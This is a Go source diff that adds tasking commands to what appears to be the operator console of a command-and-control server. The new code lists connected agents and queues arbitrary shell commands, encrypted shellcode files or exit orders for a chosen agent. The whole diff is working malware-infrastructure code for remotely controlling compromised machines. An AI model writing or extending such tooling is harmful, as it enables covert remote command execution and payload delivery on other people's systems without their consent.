@@ -5,10 +5,12 @@ import (
 	"fmt"
 	"os"
 	"os/signal"
-	"server/db"
 	"strings"
 	"syscall"
 	"time"
+
+	"server/db"
+	"server/tasks"
 )
 
 func GetConsole() {
@@ -61,9 +63,13 @@ func GetConsole() {
 				fmt.Println("clear - Clear terminal")
 				fmt.Println("exit - Exit shell")
 				fmt.Println("list - show all agents")
+				fmt.Println("task <agent_id> shell <command> - Queue shell task")
+				fmt.Println("task <agent_id> shellcode <filename> - Queue encrypted file from shellcode/")
+				fmt.Println("task <agent_id> exit - Queue exit task")
 
 			case "clear":
 				fmt.Print("\033[2J\033[H")
+
 			case "list":
 				agents, err := db.AgentList()
 				if err != nil {
@@ -84,6 +90,54 @@ func GetConsole() {
 						ago = 0
 					}
 					fmt.Printf("%-36s %-16s %ds\n", a.ID, a.IP, ago)
+				}
+
+			case "task":
+				if len(args) < 3 {
+					fmt.Println("Usage: task <agent_id> shell <command> | task <agent_id> shellcode <filename> | task <agent_id> exit")
+					continue
+				}
+
+				agentID := args[1]
+				if !db.AgentExists(agentID) {
+					fmt.Println("Agent not found:", agentID)
+					continue
+				}
+
+				switch args[2] {
+				case "shell":
+					if len(args) < 4 {
+						fmt.Println("Usage: task <agent_id> shell <command>")
+						continue
+					}
+					cmd := strings.Join(args[3:], " ")
+					if err := tasks.TaskAdd(agentID, map[string]any{"shell": cmd}); err != nil {
+						fmt.Println("Failed to queue task:", err)
+						continue
+					}
+					fmt.Printf("Shell task queued for %s\n", agentID)
+
+				case "shellcode":
+					if len(args) < 4 {
+						fmt.Println("Usage: task <agent_id> shellcode <filename>")
+						continue
+					}
+					fileName := args[3]
+					if err := tasks.QueueShellcodeFile(agentID, fileName, 32); err != nil {
+						fmt.Println("Failed to queue shellcode:", err)
+						continue
+					}
+					fmt.Printf("Shellcode '%s' queued for %s\n", fileName, agentID)
+
+				case "exit":
+					if err := tasks.TaskAdd(agentID, map[string]any{"exit": true}); err != nil {
+						fmt.Println("Failed to queue task:", err)
+						continue
+					}
+					fmt.Printf("Exit task queued for %s\n", agentID)
+
+				default:
+					fmt.Println("Unknown task type:", args[2])
 				}
 
 			case "exit":
